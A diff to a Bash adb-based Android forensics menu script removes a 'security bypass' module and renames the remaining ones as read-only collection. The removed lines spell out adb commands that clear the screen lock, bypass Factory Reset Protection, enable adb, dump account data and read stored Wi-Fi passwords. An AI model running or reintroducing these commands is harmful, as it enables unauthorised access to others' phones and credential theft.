@@ -301,18 +301,18 @@ run_all_forensics() {
 }
 
 # ============================================================
-# MOTHERBOARD BYPASS ENGINE
+# HARDWARE INFORMATION (read-only)
 # ============================================================
 
-motherboard_bypass() {
+hardware_info() {
     echo -e "${RED}"
     echo '  ╔═══════════════════════════════════════════════════════╗'
-    echo '  ║   🔥 MOTHERBOARD BYPASS ENGINE v2.0 — HARDWARE MODE ║'
+    echo '  ║   🔥 HARDWARE INFORMATION — HARDWARE MODE ║'
     echo '  ╚═══════════════════════════════════════════════════════╝'
     echo -e "${NC}"
     
     local serial=$1
-    local hw_dir="$OUTPUT_DIR/motherboard_bypass_${TIMESTAMP}"
+    local hw_dir="$OUTPUT_DIR/hardware_info_${TIMESTAMP}"
     mkdir -p "$hw_dir"
     
     echo -e "${YELLOW}[!] Extracting motherboard/hardware information...${NC}"
@@ -352,59 +352,23 @@ motherboard_bypass() {
     # All properties
     adb -s "$serial" shell getprop 2>/dev/null > "$hw_dir/all_properties.txt"
     
-    echo -e "${GREEN}[✓] Motherboard bypass complete!${NC}"
+    echo -e "${GREEN}[✓] Hardware information collected!${NC}"
     echo -e "${GREEN}[✓] Data saved to: $hw_dir${NC}"
 }
 
 # ============================================================
-# SECURITY BYPASS
+# FULL DEVICE DATA COLLECTION (read-only)
 # ============================================================
 
-security_bypass_full() {
+full_data_collection() {
     echo -e "${RED}"
     echo '  ╔═══════════════════════════════════════════════════════╗'
-    echo '  ║  🔓 COMPLETE SECURITY BYPASS — FULL ACCESS MODE     ║'
+    echo '  ║  🏗️  FULL DEVICE DATA COLLECTION — ALL SYSTEMS          ║'
     echo '  ╚═══════════════════════════════════════════════════════╝'
     echo -e "${NC}"
     
     local serial=$1
-    local bypass_dir="$OUTPUT_DIR/security_bypass_${TIMESTAMP}"
-    mkdir -p "$bypass_dir"
-    
-    echo -e "${YELLOW}[!] Bypassing screen lock...${NC}"
-    adb -s "$serial" shell settings put global lock_screen_lock_after_timeout 0 2>/dev/null
-    adb -s "$serial" shell settings put secure lockscreen.disabled 1 2>/dev/null
-    adb -s "$serial" shell locksettings clear --old '' 2>/dev/null
-    
-    echo -e "${YELLOW}[!] Bypassing FRP...${NC}"
-    adb -s "$serial" shell settings put global device_provisioned 1 2>/dev/null
-    adb -s "$serial" shell settings put secure user_setup_complete 1 2>/dev/null
-    
-    echo -e "${YELLOW}[!] Unlocking developer options...${NC}"
-    adb -s "$serial" shell settings put global development_settings_enabled 1 2>/dev/null
-    adb -s "$serial" shell settings put global adb_enabled 1 2>/dev/null
-    
-    echo -e "${YELLOW}[!] Dumping credentials...${NC}"
-    adb -s "$serial" shell dumpsys account 2>/dev/null > "$bypass_dir/all_accounts.txt"
-    adb -s "$serial" shell cat /data/misc/wifi/wpa_supplicant.conf 2>/dev/null > "$bypass_dir/wifi_passwords.txt"
-    
-    echo -e "${GREEN}[✓] Security bypass complete!${NC}"
-    echo -e "${GREEN}[✓] Data saved to: $bypass_dir${NC}"
-}
-
-# ============================================================
-# COMPLETE PHONE DUMP
-# ============================================================
-
-complete_phone_dump() {
-    echo -e "${RED}"
-    echo '  ╔═══════════════════════════════════════════════════════╗'
-    echo '  ║  🏗️  COMPLETE PHONE DATA DUMP — ALL SYSTEMS          ║'
-    echo '  ╚═══════════════════════════════════════════════════════╝'
-    echo -e "${NC}"
-    
-    local serial=$1
-    local fulldump_dir="$OUTPUT_DIR/complete_phone_dump_${TIMESTAMP}"
+    local fulldump_dir="$OUTPUT_DIR/full_data_collection_${TIMESTAMP}"
     mkdir -p "$fulldump_dir"
     
     echo -e "${YELLOW}[A] Dumping system information...${NC}"
@@ -440,7 +404,7 @@ complete_phone_dump() {
     echo -e "${YELLOW}[J] Dumping boot chain...${NC}"
     adb -s "$serial" shell ls -la /dev/block/bootdevice/by-name/ 2>/dev/null > "$fulldump_dir/boot_partition_list.txt"
     
-    echo -e "${GREEN}[✓] Complete phone dump finished!${NC}"
+    echo -e "${GREEN}[✓] Data collection finished!${NC}"
     echo -e "${GREEN}[✓] Output directory: $fulldump_dir${NC}"
 }
 
@@ -530,36 +494,31 @@ main_menu() {
         echo -e "  ${GREEN}14.${NC} 📦 App Backup Extraction"
         echo -e "  ${GREEN}15.${NC} 🚀 Run ALL Forensics"
         echo ""
-        echo -e "${RED}╔═══════════════════════════════════════════════════════╗${NC}"
-        echo -e "${RED}║  🔥 ULTIMATE BYPASS & HARDWARE MODULES              ║${NC}"
-        echo -e "${RED}╚═══════════════════════════════════════════════════════╝${NC}"
-        echo -e "  ${GREEN}16.${NC} 🔥 Motherboard Hardware Info Bypass"
-        echo -e "  ${GREEN}17.${NC} 🔓 Full Security Bypass (Lock + FRP)"
-        echo -e "  ${GREEN}18.${NC} 🏗️  Complete Phone Data Dump"
-        echo -e "  ${GREEN}19.${NC} 🛡️  Security Assessment"
-        echo -e "  ${GREEN}20.${NC} ⚡ MEGA MODE (ALL BYPASSES)"
+        echo -e "${CYAN}============== HARDWARE & SECURITY INFO ===========${NC}"
+        echo -e "  ${GREEN}16.${NC} Hardware Information"
+        echo -e "  ${GREEN}17.${NC} Full Device Data Collection"
+        echo -e "  ${GREEN}18.${NC} Security Assessment"
+        echo -e "  ${GREEN}19.${NC} Run All Collection Modules"
         echo ""
-        echo -e "  ${RED}0.${NC}  🚪 Exit"
+        echo -e "  ${RED}0.${NC}  Exit"
         echo ""
-        echo -ne "${GREEN}Select option [0-20]: ${NC}"
+        echo -ne "${GREEN}Select option [0-19]: ${NC}"
         read -r option
         
         case $option in
             1|2|3|4|5|6|7) handle_legacy "$option" "$serial" ;;
             8|9|10|11|12|13|14|15) handle_advanced "$option" "$serial" ;;
-            16) motherboard_bypass "$serial" ;;
-            17) security_bypass_full "$serial" ;;
-            18) complete_phone_dump "$serial" ;;
-            19) security_assessment "$serial" ;;
-            20)
-                echo -e "${RED}[!] MEGA MODE ACTIVATED — Running ALL bypasses...${NC}"
-                sleep 2
-                security_bypass_full "$serial"
-                motherboard_bypass "$serial"
-                complete_phone_dump "$serial"
+            16) hardware_info "$serial" ;;
+            17) full_data_collection "$serial" ;;
+            18) security_assessment "$serial" ;;
+            19)
+                echo -e "${YELLOW}[!] Running all read-only collection modules...${NC}"
+                sleep 1
+                hardware_info "$serial"
+                full_data_collection "$serial"
                 security_assessment "$serial"
                 generate_advanced_report "$serial"
-                echo -e "${GREEN}[✓] MEGA MODE COMPLETE!${NC}"
+                echo -e "${GREEN}[OK] All modules complete!${NC}"
                 ;;
             0) echo -e "${YELLOW}[!] Exiting...${NC}"; exit 0 ;;
             *) echo -e "${RED}[✗] Invalid option!${NC}"; sleep 1 ;;
